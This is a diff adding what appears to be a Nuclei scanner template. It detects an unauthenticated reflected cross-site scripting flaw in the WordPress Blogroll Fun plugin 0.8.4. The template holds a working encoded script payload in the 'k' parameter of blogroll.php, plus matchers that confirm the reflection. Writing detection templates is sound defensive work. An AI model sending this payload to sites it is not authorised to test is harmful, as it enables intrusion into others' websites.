@@ -1,0 +1,33 @@
+id: wp-blogroll-fun-xss
+info:
+  name: WordPress Blogroll Fun-Show Last Post and Last Update Time 0.8.4 - Cross-Site Scripting
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - xss
+  - unauth
+  - wp
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/blogroll-fun/blogroll.php?k=%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - 'Got: <script>alert(document.domain)</script><br>'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
